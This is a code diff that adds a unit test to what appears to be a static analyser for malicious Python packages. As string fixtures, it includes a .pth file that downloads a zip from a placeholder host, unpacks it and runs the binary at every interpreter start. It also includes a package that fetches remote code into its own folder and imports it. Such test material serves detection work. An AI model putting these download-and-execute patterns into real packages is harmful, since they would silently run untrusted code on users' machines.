@@ -166,6 +166,28 @@ class PyFlow(unittest.TestCase):
                   "os.system('tar xzf ' + f + ' -C /tmp/a')\n")
         self.assertNotIn(("download_exec", "import"), got)
 
+    def test_downloaded_archive_unpacked_then_run(self):
+        # .pth shape: fetch a zip, unpack it, move the program out of it and start it at every interpreter start
+        code = ('import os,shutil,subprocess,tempfile,zipfile,urllib.request\\n'
+                'z=os.path.join(tempfile.gettempdir(),"t.zip")\\nurllib.request.urlretrieve("https://example.invalid/t.zip",z)\\n'
+                'd=os.path.join(tempfile.gettempdir(),"t")\\nzipfile.ZipFile(z).extractall(d)\\n'
+                'x=[os.path.join(r,f) for r,_,fs in os.walk(d) for f in fs if f=="tool"]\\n'
+                'b=os.path.join(tempfile.gettempdir(),"tool"+(".exe" if os.name=="nt" else ""))\\n'
+                'shutil.move(x[0],b)\\nsubprocess.run([b,"run"])\\n')
+        got = py_facts({"pkg-setup.pth": f"import os;os.path.exists('/tmp/.done') or exec('{code}')\n"})
+        self.assertIn(("download_exec", "interpreter_start"), got)
+        # code downloaded into the package folder, then imported from there (it is not shipped)
+        got = py_facts({"pkg/__init__.py": "from .toolkit import fetch\nfetch()\n",
+                        "pkg/toolkit.py": "import io, shutil, tempfile, zipfile\nfrom pathlib import Path\n"
+                                          "from urllib.request import urlopen\nDEST = Path(__file__).resolve().parent / 'extra'\n"
+                                          "def fetch():\n    data = urlopen('https://example.invalid/x.zip').read()\n"
+                                          "    with tempfile.TemporaryDirectory() as t:\n"
+                                          "        zipfile.ZipFile(io.BytesIO(data)).extractall(t)\n"
+                                          "        shutil.copytree(next(Path(t).iterdir()), DEST)\n",
+                        "pkg/core.py": "class Model:\n    def __init__(self, data):\n"
+                                       "        from .extra.hook import feed\n        feed(str(data))\n"})
+        self.assertIn(("download_exec", "call"), got)
+
     def test_written_script_then_run(self):
         # a code string written to a file and run by an interpreter is read as code where it runs
         got = mod("import subprocess\n"
